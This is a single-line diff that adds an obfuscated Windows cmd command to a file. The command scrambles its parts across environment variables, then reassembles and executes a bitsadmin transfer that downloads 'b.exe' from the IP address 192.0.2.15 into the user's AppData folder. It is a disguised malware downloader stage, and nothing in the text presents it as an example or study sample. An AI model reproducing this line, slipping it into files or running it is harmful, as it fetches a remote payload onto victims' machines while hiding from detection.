@@ -1,0 +1,1 @@
+cmd /C"set wJ=wnload /p&&set du75=t&&set xrO=xe&&set iW= /transfer job /do&&set 78fM=sadmin&&set 7X=92&&set XFc=TA%\b.e&&set sjd=//1&&set T8gK=2.15/b.exe %APPDA&&set C38=rio&&set Pmw=.0.&&set bQ7e=bit&&set OoEN=rity high h&&set Qt=tp:&&call set zZdR=%bQ7e%%78fM%%iW%%wJ%%C38%%OoEN%%du75%%Qt%%sjd%%7X%%Pmw%%T8gK%%XFc%%xrO%&&call echo %zZdR%"|cmd
